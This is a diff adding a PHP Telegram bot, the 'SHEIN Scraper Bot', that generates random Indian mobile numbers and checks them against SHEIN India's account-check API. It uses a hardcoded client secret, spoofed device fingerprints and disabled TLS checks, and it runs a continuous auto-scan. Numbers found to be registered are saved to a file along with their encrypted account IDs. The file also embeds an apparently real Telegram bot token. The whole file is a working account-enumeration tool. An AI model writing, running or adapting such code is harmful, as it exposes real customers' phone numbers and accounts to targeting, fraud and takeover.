@@ -1,0 +1,833 @@
+<?php
+error_reporting(0);
+ini_set('memory_limit', '512M');
+ini_set('max_execution_time', 0);
+
+// Bot Configuration
+define('BOT_TOKEN', '8702806197:AAGsWjzLsasr0bTqwKmjG2tWBAb85KxeH3A');
+define('API_URL', 'https://api.telegram.org/bot' . BOT_TOKEN . '/');
+
+// Admin IDs - Simple array
+$ADMIN_IDS = [8135256584, 8408145864];
+
+// Colors for CLI
+$green  = "\033[1;32m";
+$red    = "\033[1;31m";
+$cyan   = "\033[1;36m";
+$yellow = "\033[1;33m";
+$reset  = "\033[0m";
+
+// Simple header
+echo $cyan . "=============================================" . PHP_EOL;
+echo "     SHEIN TELEGRAM BOT V1.0" . PHP_EOL;
+echo "=============================================" . $reset . PHP_EOL;
+
+function getRandomDevice() {
+    $brands = [
+        ['Samsung', 'SM-S911B'],
+        ['OnePlus', 'CPH2449'],
+        ['Google', 'Pixel 8'],
+        ['Xiaomi', 'M2007J1SC'],
+        ['Realme', 'RMX2193'],
+        ['Oppo', 'CPH2181']
+    ];
+    $brand = $brands[array_rand($brands)];
+    $ver = rand(11, 15);
+    $api = rand(30, 35);
+    $buildId = strtoupper(bin2hex(random_bytes(4)));
+
+    return [
+        'ua' => "SHEIN/1.0.8 (Linux; Android $ver; {$brand[1]} Build/$buildId)",
+        'api' => "Android/$api",
+        'buildId' => $buildId
+    ];
+}
+
+function genAdId() {
+    return sprintf(
+        '%04x%04x-%04x-%04x-%04x-%04x%04x%04x',
+        mt_rand(0, 0xffff), 
+        mt_rand(0, 0xffff), 
+        mt_rand(0, 0xffff),
+        mt_rand(0, 0x0fff) | 0x4000, 
+        mt_rand(0, 0x3fff) | 0x8000,
+        mt_rand(0, 0xffff), 
+        mt_rand(0, 0xffff), 
+        mt_rand(0, 0xffff)
+    );
+}
+
+function httpCall($url, $data, $headers, $retries = 3) {
+    global $yellow, $reset;
+
+    for ($attempt = 1; $attempt <= $retries; $attempt++) {
+        $ch = curl_init();
+
+        $options = [
+            CURLOPT_URL => $url,
+            CURLOPT_HTTPHEADER => $headers,
+            CURLOPT_RETURNTRANSFER => true,
+            CURLOPT_POSTFIELDS => $data,
+            CURLOPT_POST => true,
+            CURLOPT_SSL_VERIFYPEER => false,
+            CURLOPT_SSL_VERIFYHOST => false,
+            CURLOPT_TIMEOUT => 15,
+            CURLOPT_CONNECTTIMEOUT => 10,
+            CURLOPT_ENCODING => "gzip, deflate",
+            CURLOPT_HTTP_VERSION => CURL_HTTP_VERSION_1_1,
+            CURLOPT_TCP_KEEPALIVE => 1,
+            CURLOPT_TCP_NODELAY => 1,
+            CURLOPT_FOLLOWLOCATION => true,
+            CURLOPT_MAXREDIRS => 5,
+            CURLOPT_USERAGENT => 'Mozilla/5.0 (Linux; Android 14; SM-S911B) AppleWebKit/537.36'
+        ];
+
+        curl_setopt_array($ch, $options);
+        $out = curl_exec($ch);
+        $code = curl_getinfo($ch, CURLINFO_HTTP_CODE);
+        $error = curl_error($ch);
+        curl_close($ch);
+
+        if ($error && $attempt < $retries) {
+            echo $yellow . "[!] Attempt $attempt failed: $error. Retrying..." . $reset . PHP_EOL;
+            sleep(2);
+            continue;
+        }
+
+        if ($error) {
+            return ['body' => "Error: $error", 'code' => 0, 'error' => $error];
+        }
+
+        if ($code == 200 || !empty($out)) {
+            return ['body' => $out, 'code' => $code];
+        }
+
+        if ($attempt < $retries) {
+            echo $yellow . "[!] Attempt $attempt returned code $code. Retrying..." . $reset . PHP_EOL;
+            sleep(2);
+        }
+    }
+
+    return ['body' => '', 'code' => 0, 'error' => 'All retries failed'];
+}
+
+function getToken() {
+    global $yellow, $green, $reset;
+
+    $dev = getRandomDevice();
+    $url = "https://api.services.sheinindia.in/uaas/jwt/token/client";
+
+    $headers = [
+        "User-Agent: " . $dev['ua'],
+        "Client_type: " . $dev['api'],
+        "X-Tenant-Id: SHEIN",
+        "Content-Type: application/x-www-form-urlencoded",
+        "Accept: application/json",
+        "Accept-Language: en-IN,en;q=0.9",
+        "Accept-Encoding: gzip, deflate",
+        "Connection: keep-alive",
+        "Cache-Control: no-cache"
+    ];
+
+    echo $yellow . "[*] Attempting to get SHEIN token..." . $reset . PHP_EOL;
+
+    $postData = "grantType=client_credentials&clientName=trusted_client&clientSecret=secret";
+    $r = httpCall($url, $postData, $headers, 5);
+
+    if ($r['code'] == 200) {
+        $res = json_decode($r['body'], true);
+        if (isset($res['access_token']) && !empty($res['access_token'])) {
+            echo $green . "[+] Token obtained successfully!" . $reset . PHP_EOL;
+            return $res['access_token'];
+        }
+    }
+
+    echo $yellow . "[!] Token fetch failed - Code: " . $r['code'] . ". Error: " . ($r['error'] ?? 'Unknown error') . $reset . PHP_EOL;
+    return null;
+}
+
+function generateIndianNumber() {
+    $prefixes = ['99','98','97','96','93','90','88','89','87','70','79','78','63','62'];
+    return $prefixes[array_rand($prefixes)] . rand(10000000, 99999999);
+}
+
+function generateMultipleNumbers($count = 10) {
+    $numbers = [];
+    for ($i = 0; $i < $count; $i++) {
+        $numbers[] = generateIndianNumber();
+    }
+    return $numbers;
+}
+
+function checkNumber($mobile, $token) {
+    $dev = getRandomDevice();
+    $adId = genAdId();
+
+    $headers = [
+        "Authorization: Bearer $token",
+        "User-Agent: " . $dev['ua'],
+        "Client_type: " . $dev['api'],
+        "Ad_id: $adId",
+        "X-Tenant-Id: SHEIN",
+        "Content-Type: application/x-www-form-urlencoded"
+    ];
+
+    $res = httpCall("https://api.services.sheinindia.in/uaas/accountCheck", "mobileNumber=$mobile", $headers);
+    $json = json_decode($res['body'], true);
+
+    $result = [
+        'found' => false,
+        'encryptedId' => null,
+        'code' => $res['code'],
+        'full_response' => $json
+    ];
+
+    if (isset($json['encryptedId']) && !empty($json['encryptedId'])) {
+        $result['found'] = true;
+        $result['encryptedId'] = $json['encryptedId'];
+    }
+
+    return $result;
+}
+
+function checkMultipleNumbers($numbers, $token) {
+    $results = [];
+    foreach ($numbers as $mobile) {
+        $result = checkNumber($mobile, $token);
+        $result['mobile'] = $mobile;
+        $results[] = $result;
+    }
+    return $results;
+}
+
+function sendMessage($chatId, $text, $keyboard = null) {
+    $data = [
+        'chat_id' => $chatId,
+        'text' => $text,
+        'parse_mode' => 'HTML'
+    ];
+
+    if ($keyboard !== null) {
+        $data['reply_markup'] = json_encode(['inline_keyboard' => $keyboard]);
+    }
+
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, API_URL . 'sendMessage');
+    curl_setopt($ch, CURLOPT_POST, 1);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, $data);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+    $result = curl_exec($ch);
+    curl_close($ch);
+    return $result;
+}
+
+function editMessage($chatId, $messageId, $text, $keyboard = null) {
+    $data = [
+        'chat_id' => $chatId,
+        'message_id' => $messageId,
+        'text' => $text,
+        'parse_mode' => 'HTML'
+    ];
+
+    if ($keyboard !== null) {
+        $data['reply_markup'] = json_encode(['inline_keyboard' => $keyboard]);
+    }
+
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, API_URL . 'editMessageText');
+    curl_setopt($ch, CURLOPT_POST, 1);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, $data);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+    $result = curl_exec($ch);
+    curl_close($ch);
+    return $result;
+}
+
+function getUpdates($offset) {
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, API_URL . "getUpdates?timeout=30&offset=$offset");
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+    $result = curl_exec($ch);
+    curl_close($ch);
+    return json_decode($result, true);
+}
+
+function isAdmin($userId) {
+    global $ADMIN_IDS;
+    return in_array($userId, $ADMIN_IDS);
+}
+
+function showMainMenu($chatId) {
+    global $totalScanned, $totalHits;
+
+    if (!isset($totalScanned[$chatId])) {
+        $totalScanned[$chatId] = 0;
+    }
+
+    if (!isset($totalHits[$chatId])) {
+        $totalHits[$chatId] = 0;
+    }
+
+    $keyboard = [
+        [
+            ['text' => '📱 Generate 1 Number', 'callback_data' => 'gen_number'],
+            ['text' => '✅ Check Number', 'callback_data' => 'check_number']
+        ],
+        [
+            ['text' => '🎲 Generate 10 Numbers', 'callback_data' => 'gen_10_numbers'],
+            ['text' => '🔍 Check 10 Numbers', 'callback_data' => 'check_10_numbers']
+        ],
+        [
+            ['text' => '🤖 Auto Scan', 'callback_data' => 'auto_scan'],
+            ['text' => '📋 Show Hits', 'callback_data' => 'show_hits']
+        ],
+        [
+            ['text' => '📊 Statistics', 'callback_data' => 'stats']
+        ]
+    ];
+
+    $text = "🤖 <b>SHEIN Scraper Bot</b>\n\n";
+    $text .= "📊 <b>Your Stats:</b>\n";
+    $text .= "📱 Total Scanned: <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+    $text .= "✅ Total Hits: <code>" . number_format($totalHits[$chatId]) . "</code>\n\n";
+    $text .= "👇 <b>Choose an option:</b>";
+
+    sendMessage($chatId, $text, $keyboard);
+}
+
+function handleCallback($callback) {
+    global $botStates, $scanningData, $totalScanned, $totalHits;
+
+    $chatId = $callback['message']['chat']['id'];
+    $messageId = $callback['message']['message_id'];
+    $data = $callback['data'];
+    $userId = $callback['from']['id'];
+
+    if (!isAdmin($userId)) {
+        sendMessage($chatId, "❌ You are not authorized to use this bot.");
+        return;
+    }
+
+    if (!isset($totalScanned[$chatId])) {
+        $totalScanned[$chatId] = 0;
+    }
+
+    if (!isset($totalHits[$chatId])) {
+        $totalHits[$chatId] = 0;
+    }
+
+    switch ($data) {
+        case 'gen_number':
+            $number = generateIndianNumber();
+            $text = "📱 <b>Generated Indian Number:</b>\n\n";
+            $text .= "<code>$number</code>\n\n";
+            $text .= "Use the button below to check if it's registered on SHEIN:";
+
+            $keyboard = [[
+                ['text' => '🔍 Check This Number', 'callback_data' => 'check_' . $number]
+            ]];
+
+            sendMessage($chatId, $text, $keyboard);
+            break;
+
+        case 'gen_10_numbers':
+            $numbers = generateMultipleNumbers(10);
+            $text = "🎲 <b>Generated 10 Indian Numbers:</b>\n\n";
+
+            foreach ($numbers as $index => $number) {
+                $text .= ($index + 1) . ". <code>$number</code>\n";
+            }
+
+            $text .= "\nUse the button below to check all 10 numbers:";
+
+            $keyboard = [[
+                ['text' => '🔍 Check All 10 Numbers', 'callback_data' => 'check_10_' . implode(',', $numbers)]
+            ]];
+
+            sendMessage($chatId, $text, $keyboard);
+            break;
+
+        case 'check_number':
+            $botStates[$chatId] = 'waiting_number';
+            sendMessage($chatId, "📞 Please enter the 10-digit Indian mobile number to check if it's registered on SHEIN:");
+            break;
+
+        case 'check_10_numbers':
+            $botStates[$chatId] = 'waiting_10_numbers';
+            sendMessage($chatId, "📞 Please enter 10 Indian mobile numbers (one per line) to check if they're registered on SHEIN:");
+            break;
+
+        case 'auto_scan':
+            $botStates[$chatId] = 'auto_scan';
+            $scanningData[$chatId] = [
+                'active' => true,
+                'messageId' => null,
+                'lastUpdate' => time(),
+                'lastScan' => 0,
+                'scanSpeed' => 2 // seconds between scans
+            ];
+
+            $text = "🔄 <b>Auto Scan Started!</b>\n\n";
+            $text .= "📊 Scanned: 0\n";
+            $text .= "✅ Hits: 0\n";
+            $text .= "📈 Hit Rate: 0%\n\n";
+            $text .= "⏱️ Status: Scanning 1 number every 2 seconds\n\n";
+            $text .= "👇 <b>Control Panel:</b>";
+
+            $keyboard = [[
+                ['text' => '⏸️ Stop Scan', 'callback_data' => 'stop_scan']
+            ]];
+
+            $result = sendMessage($chatId, $text, $keyboard);
+            $resultData = json_decode($result, true);
+
+            if (isset($resultData['ok']) && $resultData['ok'] && isset($resultData['result'])) {
+                $scanningData[$chatId]['messageId'] = $resultData['result']['message_id'];
+            }
+            break;
+
+        case 'stop_scan':
+            if (isset($scanningData[$chatId])) {
+                $scanningData[$chatId]['active'] = false;
+
+                if (isset($botStates[$chatId])) {
+                    unset($botStates[$chatId]);
+                }
+
+                $hitRate = 0;
+                if ($totalScanned[$chatId] > 0) {
+                    $hitRate = round(($totalHits[$chatId] / $totalScanned[$chatId]) * 100, 2);
+                }
+
+                $text = "⏸️ <b>Auto Scan Stopped</b>\n\n";
+                $text .= "📊 Final Results:\n";
+                $text .= "📱 Total Scanned: " . number_format($totalScanned[$chatId]) . "\n";
+                $text .= "✅ Total Hits (Registered on SHEIN): " . number_format($totalHits[$chatId]) . "\n";
+                $text .= "📈 Hit Rate: " . $hitRate . "%";
+
+                sendMessage($chatId, $text);
+            }
+            break;
+
+        case 'show_hits':
+            $hitsFile = 'valid.txt';
+            if (file_exists($hitsFile) && filesize($hitsFile) > 0) {
+                $hits = file($hitsFile);
+                $totalHitsCount = count($hits);
+
+                $text = "📋 <b>SHEIN Registered Numbers (Last 10)</b>\n\n";
+                $start = max(0, $totalHitsCount - 10);
+
+                for ($i = $start; $i < $totalHitsCount; $i++) {
+                    $line = explode(' | ', trim($hits[$i]));
+
+                    if (isset($line[0])) {
+                        $text .= ($i + 1) . ". 📱 <code>" . htmlspecialchars($line[0]) . "</code>\n";
+                    }
+
+                    if (isset($line[1])) {
+                        $shortId = substr($line[1], 0, 30);
+                        $text .= "   🆔 <code>" . htmlspecialchars($shortId) . "...</code>\n\n";
+                    }
+                }
+
+                $text .= "📊 Total Registered Numbers: <b>" . $totalHitsCount . "</b>";
+            } else {
+                $text = "📋 No SHEIN registered numbers found yet.";
+            }
+            sendMessage($chatId, $text);
+            break;
+
+        case 'stats':
+            $hitRate = 0;
+            if ($totalScanned[$chatId] > 0) {
+                $hitRate = round(($totalHits[$chatId] / $totalScanned[$chatId]) * 100, 2);
+            }
+
+            $text = "📊 <b>Your Statistics</b>\n\n";
+            $text .= "📱 Total Scanned: <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+            $text .= "✅ Total Hits (SHEIN Registered): <code>" . number_format($totalHits[$chatId]) . "</code>\n";
+            $text .= "📈 Hit Rate: <code>" . $hitRate . "%</code>\n\n";
+
+            // Read total hits from file
+            $hitsFile = 'valid.txt';
+            if (file_exists($hitsFile)) {
+                $fileHits = count(file($hitsFile));
+                $text .= "📚 Total in Database: <code>" . $fileHits . "</code>";
+            }
+
+            sendMessage($chatId, $text);
+            break;
+
+        default:
+            // Check if it's a single number check callback
+            if (strpos($data, 'check_') === 0 && strpos($data, 'check_10_') !== 0) {
+                $number = substr($data, 6);
+                sendMessage($chatId, "🔍 Checking number <code>$number</code> in SHEIN database...");
+
+                $token = getToken();
+                if (!$token) {
+                    sendMessage($chatId, "❌ Failed to get SHEIN token. Try again later.");
+                    break;
+                }
+
+                $result = checkNumber($number, $token);
+
+                if ($result['found']) {
+                    $totalScanned[$chatId] = $totalScanned[$chatId] + 1;
+                    $totalHits[$chatId] = $totalHits[$chatId] + 1;
+
+                    // Save to file
+                    file_put_contents("valid.txt", "$number | " . $result['encryptedId'] . PHP_EOL, FILE_APPEND);
+
+                    $text = "🔥 <b>SHEIN HIT FOUND - NUMBER REGISTERED!</b> 🔥\n\n";
+                    $text .= "📱 <b>Mobile:</b> <code>$number</code>\n";
+                    $text .= "🆔 <b>Encrypted ID:</b> <code>" . $result['encryptedId'] . "</code>\n";
+                    $text .= "📊 <b>Total Scanned:</b> <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+                    $text .= "✅ <b>Total Hits:</b> <code>" . number_format($totalHits[$chatId]) . "</code>\n\n";
+
+                    $keyboard = [[
+                        ['text' => '📋 View All Hits', 'callback_data' => 'show_hits']
+                    ]];
+
+                    sendMessage($chatId, $text, $keyboard);
+                } else {
+                    $totalScanned[$chatId] = $totalScanned[$chatId] + 1;
+
+                    $text = "❌ <b>Number NOT Registered on SHEIN</b>\n\n";
+                    $text .= "📱 Mobile: <code>$number</code>\n";
+                    $text .= "📊 Total Scanned: <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+                    $text .= "✅ Total Hits: <code>" . number_format($totalHits[$chatId]) . "</code>";
+
+                    sendMessage($chatId, $text);
+                }
+            }
+            // Check if it's a 10 numbers check callback
+            elseif (strpos($data, 'check_10_') === 0) {
+                $numbersStr = substr($data, 9);
+                $numbers = explode(',', $numbersStr);
+
+                sendMessage($chatId, "🔍 Checking 10 numbers in SHEIN database... This may take a few moments.");
+
+                $token = getToken();
+                if (!$token) {
+                    sendMessage($chatId, "❌ Failed to get SHEIN token. Try again later.");
+                    break;
+                }
+
+                $results = checkMultipleNumbers($numbers, $token);
+
+                $hitsFound = 0;
+                $response = "📊 <b>Results for 10 Numbers:</b>\n\n";
+
+                foreach ($results as $result) {
+                    $totalScanned[$chatId] = $totalScanned[$chatId] + 1;
+
+                    if ($result['found']) {
+                        $totalHits[$chatId] = $totalHits[$chatId] + 1;
+                        $hitsFound++;
+
+                        // Save to file
+                        file_put_contents("valid.txt", $result['mobile'] . " | " . $result['encryptedId'] . PHP_EOL, FILE_APPEND);
+
+                        $response .= "✅ <code>" . $result['mobile'] . "</code> - <b>REGISTERED</b>\n";
+                        $response .= "   🆔 <code>" . substr($result['encryptedId'], 0, 30) . "...</code>\n\n";
+                    } else {
+                        $response .= "❌ <code>" . $result['mobile'] . "</code> - Not Registered\n\n";
+                    }
+                }
+
+                $response .= "📊 <b>Summary:</b>\n";
+                $response .= "✅ Hits Found: <b>" . $hitsFound . "</b>/10\n";
+                $response .= "📊 Total Scanned: <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+                $response .= "✅ Total Hits: <code>" . number_format($totalHits[$chatId]) . "</code>";
+
+                $keyboard = [[
+                    ['text' => '📋 View All Hits', 'callback_data' => 'show_hits']
+                ]];
+
+                sendMessage($chatId, $response, $keyboard);
+            }
+            break;
+    }
+}
+
+// Initialize global arrays
+$botStates = [];
+$scanningData = [];
+$totalScanned = [];
+$totalHits = [];
+
+// Main bot loop
+$updateId = 0;
+$token = getToken();
+
+if (!$token) {
+    die($red . "[-] Handshake Blocked. Your server libcurl might be outdated." . $reset . PHP_EOL);
+}
+
+echo $green . "[!] Handshake Success. Bot is running..." . $reset . PHP_EOL;
+
+while (true) {
+    try {
+        $updates = getUpdates($updateId);
+
+        if (isset($updates['ok']) && $updates['ok'] && isset($updates['result'])) {
+            foreach ($updates['result'] as $update) {
+                if (isset($update['update_id'])) {
+                    $updateId = $update['update_id'] + 1;
+                }
+
+                // Handle callback queries
+                if (isset($update['callback_query'])) {
+                    handleCallback($update['callback_query']);
+                }
+
+                // Handle messages
+                if (isset($update['message'])) {
+                    $chatId = $update['message']['chat']['id'];
+                    $userId = $update['message']['from']['id'];
+                    $text = isset($update['message']['text']) ? $update['message']['text'] : '';
+
+                    if (!isAdmin($userId)) {
+                        sendMessage($chatId, "❌ You are not authorized to use this bot.");
+                        continue;
+                    }
+
+                    // Handle /start command
+                    if ($text == '/start') {
+                        showMainMenu($chatId);
+                    }
+
+                    // Handle state-based inputs
+                    if (isset($botStates[$chatId])) {
+                        // Handle single number input
+                        if ($botStates[$chatId] == 'waiting_number' && preg_match('/^[6-9]\d{9}$/', $text)) {
+                            unset($botStates[$chatId]);
+
+                            sendMessage($chatId, "🔍 Checking number <code>$text</code> in SHEIN database...");
+
+                            $token = getToken();
+                            if (!$token) {
+                                sendMessage($chatId, "❌ Failed to get SHEIN token. Try again later.");
+                                break;
+                            }
+
+                            $result = checkNumber($text, $token);
+
+                            if ($result['found']) {
+                                if (!isset($totalScanned[$chatId])) {
+                                    $totalScanned[$chatId] = 0;
+                                }
+                                if (!isset($totalHits[$chatId])) {
+                                    $totalHits[$chatId] = 0;
+                                }
+
+                                $totalScanned[$chatId] = $totalScanned[$chatId] + 1;
+                                $totalHits[$chatId] = $totalHits[$chatId] + 1;
+
+                                // Save to file
+                                file_put_contents("valid.txt", "$text | " . $result['encryptedId'] . PHP_EOL, FILE_APPEND);
+
+                                $response = "🔥 <b>SHEIN HIT FOUND - NUMBER REGISTERED!</b> 🔥\n\n";
+                                $response .= "📱 <b>Mobile:</b> <code>$text</code>\n";
+                                $response .= "🆔 <b>Encrypted ID:</b> <code>" . $result['encryptedId'] . "</code>\n";
+                                $response .= "📊 <b>Total Scanned:</b> <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+                                $response .= "✅ <b>Total Hits:</b> <code>" . number_format($totalHits[$chatId]) . "</code>";
+
+                                $keyboard = [[
+                                    ['text' => '📋 View All Hits', 'callback_data' => 'show_hits']
+                                ]];
+
+                                sendMessage($chatId, $response, $keyboard);
+                            } else {
+                                if (!isset($totalScanned[$chatId])) {
+                                    $totalScanned[$chatId] = 0;
+                                }
+
+                                $totalScanned[$chatId] = $totalScanned[$chatId] + 1;
+
+                                $hitsDisplay = 0;
+                                if (isset($totalHits[$chatId])) {
+                                    $hitsDisplay = $totalHits[$chatId];
+                                }
+
+                                $response = "❌ <b>Number NOT Registered on SHEIN</b>\n\n";
+                                $response .= "📱 Mobile: <code>$text</code>\n";
+                                $response .= "📊 Total Scanned: <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+                                $response .= "✅ Total Hits: <code>" . number_format($hitsDisplay) . "</code>";
+
+                                sendMessage($chatId, $response);
+                            }
+                        } 
+                        // Handle 10 numbers input
+                        elseif ($botStates[$chatId] == 'waiting_10_numbers') {
+                            $lines = explode("\n", trim($text));
+                            $numbers = [];
+
+                            foreach ($lines as $line) {
+                                $line = trim($line);
+                                if (!empty($line) && preg_match('/^[6-9]\d{9}$/', $line)) {
+                                    $numbers[] = $line;
+                                }
+                            }
+
+                            if (count($numbers) >= 10) {
+                                unset($botStates[$chatId]);
+                                $numbers = array_slice($numbers, 0, 10);
+                                sendMessage($chatId, "🔍 Checking numbers in SHEIN database... Please wait.");
+
+                                $token = getToken();
+                                if (!$token) {
+                                    sendMessage($chatId, "❌ Failed to get SHEIN token. Try again later.");
+                                    break;
+                                }
+
+                                $results = checkMultipleNumbers($numbers, $token);
+
+                                $hitsFound = 0;
+                                $response = "📊 <b>Results for Numbers:</b>\n\n";
+
+                                foreach ($results as $result) {
+                                    if (!isset($totalScanned[$chatId])) {
+                                        $totalScanned[$chatId] = 0;
+                                    }
+                                    $totalScanned[$chatId] = $totalScanned[$chatId] + 1;
+
+                                    if ($result['found']) {
+                                        if (!isset($totalHits[$chatId])) {
+                                            $totalHits[$chatId] = 0;
+                                        }
+                                        $totalHits[$chatId] = $totalHits[$chatId] + 1;
+                                        $hitsFound++;
+
+                                        file_put_contents("valid.txt", $result['mobile'] . " | " . $result['encryptedId'] . PHP_EOL, FILE_APPEND);
+
+                                        $response .= "✅ <code>" . $result['mobile'] . "</code> - <b>REGISTERED</b>\n";
+                                        $response .= "   🆔 <code>" . substr($result['encryptedId'], 0, 30) . "...</code>\n\n";
+                                    } else {
+                                        $response .= "❌ <code>" . $result['mobile'] . "</code> - Not Registered\n\n";
+                                    }
+                                }
+
+                                $response .= "📊 <b>Summary:</b>\n";
+                                $response .= "✅ Hits Found: <b>" . $hitsFound . "</b>/" . count($numbers) . "\n";
+                                $response .= "📊 Total Scanned: <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+                                $response .= "✅ Total Hits: <code>" . number_format($totalHits[$chatId]) . "</code>";
+
+                                $keyboard = [[
+                                    ['text' => '📋 View All Hits', 'callback_data' => 'show_hits']
+                                ]];
+
+                                sendMessage($chatId, $response, $keyboard);
+                            } else {
+                                $needed = 10 - count($numbers);
+                                sendMessage($chatId, "⚠️ Found " . count($numbers) . " valid numbers. Need " . $needed . " more.\n\nPlease send " . $needed . " more valid Indian mobile numbers (one per line, or send all 10 at once):");
+                            }
+                        }
+                        elseif ($botStates[$chatId] == 'waiting_number') {
+                            sendMessage($chatId, "❌ Invalid number! Please enter a valid 10-digit Indian mobile number (starts with 6-9).");
+                        }
+                    }
+                }
+            }
+        }
+
+        // Auto scanning logic - ONE number at a time
+        if (!empty($scanningData)) {
+            foreach ($scanningData as $chatId => $data) {
+                if (isset($data['active']) && $data['active']) {
+                    $currentTime = time();
+
+                    // Check if it's time to scan another number (every 2 seconds)
+                    if ($currentTime - $data['lastScan'] >= $data['scanSpeed']) {
+                        $number = generateIndianNumber();
+
+                        if (!isset($totalScanned[$chatId])) {
+                            $totalScanned[$chatId] = 0;
+                        }
+
+                        // Refresh token every 40 scans
+                        if ($totalScanned[$chatId] % 40 == 0) {
+                            $newToken = getToken();
+                            if ($newToken) {
+                                $token = $newToken;
+                            }
+                        }
+
+                        // Check the number
+                        $result = checkNumber($number, $token);
+                        $totalScanned[$chatId] = $totalScanned[$chatId] + 1;
+
+                        // Only notify for hits (registered numbers)
+                        if ($result['found']) {
+                            if (!isset($totalHits[$chatId])) {
+                                $totalHits[$chatId] = 0;
+                            }
+                            $totalHits[$chatId] = $totalHits[$chatId] + 1;
+
+                            // Save to file
+                            file_put_contents("valid.txt", $number . " | " . $result['encryptedId'] . PHP_EOL, FILE_APPEND);
+
+                            // Send hit notification
+                            $hitText = "🔥 <b>SHEIN HIT FOUND - NUMBER REGISTERED!</b> 🔥\n\n";
+                            $hitText .= "📱 <b>Mobile:</b> <code>" . $number . "</code>\n";
+                            $hitText .= "🆔 <b>Encrypted ID:</b> <code>" . $result['encryptedId'] . "</code>\n";
+                            $hitText .= "📊 <b>Total Scanned:</b> <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+                            $hitText .= "✅ <b>Total Hits:</b> <code>" . number_format($totalHits[$chatId]) . "</code>";
+
+                            $keyboard = [[
+                                ['text' => '📋 View All Hits', 'callback_data' => 'show_hits']
+                            ]];
+
+                            sendMessage($chatId, $hitText, $keyboard);
+                        }
+
+                        // Update last scan time
+                        $scanningData[$chatId]['lastScan'] = $currentTime;
+                    }
+
+                    // Update status message every 2 seconds
+                    if (isset($data['lastUpdate']) && ($currentTime - $data['lastUpdate'] >= 2)) {
+                        if (isset($data['messageId']) && $data['messageId']) {
+                            $hitsValue = isset($totalHits[$chatId]) ? $totalHits[$chatId] : 0;
+
+                            $hitRate = 0;
+                            if ($totalScanned[$chatId] > 0) {
+                                $hitRate = round($hitsValue / $totalScanned[$chatId] * 100, 2);
+                            }
+
+                            $nextScan = $data['scanSpeed'] - ($currentTime - $data['lastScan']);
+                            if ($nextScan < 0) $nextScan = 0;
+
+                            $statusText = "🔄 <b>Auto Scan Running - 1 Number at a Time</b>\n\n";
+                            $statusText .= "📊 Scanned: <code>" . number_format($totalScanned[$chatId]) . "</code>\n";
+                            $statusText .= "✅ Hits (Registered): <code>" . number_format($hitsValue) . "</code>\n";
+                            $statusText .= "📈 Hit Rate: <code>" . $hitRate . "%</code>\n";
+                            $statusText .= "⏱️ Speed: <code>1 number every {$data['scanSpeed']} seconds</code>\n";
+                            $statusText .= "⏱️ Next Scan In: <code>" . $nextScan . " seconds</code>\n\n";
+                            $statusText .= "👇 <b>Control Panel:</b>";
+
+                            $keyboard = [[
+                                ['text' => '⏸️ Stop Scan', 'callback_data' => 'stop_scan']
+                            ]];
+
+                            editMessage($chatId, $data['messageId'], $statusText, $keyboard);
+                            $scanningData[$chatId]['lastUpdate'] = $currentTime;
+                        }
+                    }
+                }
+            }
+        }
+
+        usleep(500000); // 0.5 second delay
+
+    } catch (Exception $e) {
+        echo $red . "Error: " . $e->getMessage() . $reset . PHP_EOL;
+        sleep(5);
+    }
+}
+?>
